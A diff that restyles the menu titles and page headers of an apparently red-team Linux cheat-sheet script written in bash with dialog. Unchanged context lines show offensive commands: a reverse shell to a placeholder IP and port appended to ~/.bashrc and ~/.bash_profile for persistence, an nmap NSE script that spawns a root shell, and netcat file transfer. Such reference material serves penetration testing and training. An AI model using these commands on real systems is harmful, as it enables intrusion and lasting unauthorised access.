@@ -5,16 +5,16 @@ red_linux() {
     while true; do
         local c
         c=$(dialog --backtitle "$(backtitle)" \
-            --title "  🐧 RED — Linux  " \
-            --menu "\n  Linux Enumeration & Exploitation:\n" 20 65 8 \
-            "1" "  🔎  Situational Awareness" \
-            "2" "  🌐  Network Config & DNS" \
-            "3" "  📁  File Manipulation" \
-            "4" "  🔒  Persistence Techniques" \
-            "5" "  ⬆️   Privilege Escalation" \
-            "6" "  🛠️   Tools — SSH, TCPDump, Screen" \
-            "7" "  🔥  IPTables — Red team use" \
-            "8" "  ☀️   Solaris OS Commands" \
+            --title " Red team: Linux " \
+            --menu "\n  Choose one:\n" 20 65 8 \
+            "1" "Situational awareness" \
+            "2" "Network settings and DNS" \
+            "3" "File manipulation" \
+            "4" "Persistence techniques" \
+            "5" "Privilege escalation" \
+            "6" "Tools: SSH, tcpdump, Screen" \
+            "7" "iptables for a red team" \
+            "8" "Solaris OS commands" \
             3>&1 1>&2 2>&3) || return 0
         case "$c" in
             1) _red_lin_situ ;;
@@ -29,10 +29,8 @@ red_linux() {
     done
 }
 
-_red_lin_situ() { show_page "Linux — Situational Awareness" \
-"═══════════════════════════════════════════════════════════════
-  Linux — Situational Awareness                        [RED]
-═══════════════════════════════════════════════════════════════
+_red_lin_situ() { show_page "Linux: situational awareness" \
+"  Linux: situational awareness
 
   OS + SYSTEM INFO
     df -h                    Disk usage
@@ -72,10 +70,8 @@ _red_lin_situ() { show_page "Linux — Situational Awareness" \
     apt-get update && apt-get upgrade
     apt-get dist-upgrade"; }
 
-_red_lin_net() { show_page "Linux — Network Config & DNS" \
-"═══════════════════════════════════════════════════════════════
-  Linux — Network Config & DNS                         [RED]
-═══════════════════════════════════════════════════════════════
+_red_lin_net() { show_page "Linux: network settings and DNS" \
+"  Linux: network settings and DNS
 
   MONITOR SOCKETS (live every 3s)
     watch --interval 3 ss -t --all
@@ -110,10 +106,8 @@ _red_lin_net() { show_page "Linux — Network Config & DNS" \
     /etc/netplan/*.yaml      (Ubuntu 18+)
     /etc/sysconfig/network-scripts/  (RedHat)"; }
 
-_red_lin_files() { show_page "Linux — File Manipulation" \
-"═══════════════════════════════════════════════════════════════
-  Linux — File Manipulation                            [RED]
-═══════════════════════════════════════════════════════════════
+_red_lin_files() { show_page "Linux: file manipulation" \
+"  Linux: file manipulation
 
   FILE OPERATIONS
     diff <FILE_A> <FILE_B>
@@ -155,10 +149,8 @@ _red_lin_files() { show_page "Linux — File Manipulation" \
     cat <FILE> | grep -Eo '(http|https)://[a-zA-Z0-9./?=_%:-]*' | sort -u
     wget http://<URL> -O <FILE> -o /dev/null"; }
 
-_red_lin_persist() { show_page "Linux — Persistence Techniques" \
-"═══════════════════════════════════════════════════════════════
-  Linux — Persistence Techniques                       [RED]
-═══════════════════════════════════════════════════════════════
+_red_lin_persist() { show_page "Linux: persistence techniques" \
+"  Linux: persistence techniques
 
   RC.LOCAL (startup script)
     nano /etc/rc.local
@@ -203,10 +195,8 @@ _red_lin_persist() { show_page "Linux — Persistence Techniques" \
     echo \"bash -i >& /dev/tcp/<IP>/<PORT> 0>&1\" >> ~/.bashrc
     echo \"bash -i >& /dev/tcp/<IP>/<PORT> 0>&1\" >> ~/.bash_profile"; }
 
-_red_lin_privesc() { show_page "Linux — Privilege Escalation" \
-"═══════════════════════════════════════════════════════════════
-  Linux — Privilege Escalation                         [RED]
-═══════════════════════════════════════════════════════════════
+_red_lin_privesc() { show_page "Linux: privilege escalation" \
+"  Linux: privilege escalation
 
   AUTOMATED TOOLS
     # LinPEAS (most comprehensive)
@@ -254,10 +244,8 @@ _red_lin_privesc() { show_page "Linux — Privilege Escalation" \
     echo \"os.execute('/bin/sh')\" > exploit.nse
     sudo nmap --script=exploit.nse"; }
 
-_red_lin_tools() { show_page "Linux — Tools (SSH, TCPDump, Screen, Netcat)" \
-"═══════════════════════════════════════════════════════════════
-  Linux — Essential Tools                              [RED]
-═══════════════════════════════════════════════════════════════
+_red_lin_tools() { show_page "Linux: tools (SSH, tcpdump, Screen, Netcat)" \
+"  Linux: tools
 
   SSH
     /etc/ssh/ssh_known_hosts    System-wide known hosts
@@ -308,10 +296,8 @@ _red_lin_tools() { show_page "Linux — Tools (SSH, TCPDump, Screen, Netcat)" \
     nc -w 3 <IP> <PORT> < <FILE>  Send file
     nc -lvnp <PORT> > <FILE>      Receive file"; }
 
-_red_lin_iptables() { show_page "Linux — IPTables (Red Team)" \
-"═══════════════════════════════════════════════════════════════
-  Linux — IPTables for Red Team                        [RED]
-═══════════════════════════════════════════════════════════════
+_red_lin_iptables() { show_page "Linux: iptables for a red team" \
+"  Linux: iptables for a red team
 
   SAVE / RESTORE
     iptables-save -c > rules.out
@@ -359,10 +345,8 @@ _red_lin_iptables() { show_page "Linux — IPTables (Red Team)" \
     service <n> start / stop / status
     systemctl disable <n>"; }
 
-_red_solaris() { show_page "Solaris OS Commands" \
-"═══════════════════════════════════════════════════════════════
-  Solaris OS Commands                                  [RED]
-═══════════════════════════════════════════════════════════════
+_red_solaris() { show_page "Solaris OS commands" \
+"  Solaris OS commands
 
   FILE SYSTEM STRUCTURE
     /etc/vfstab          Mount table
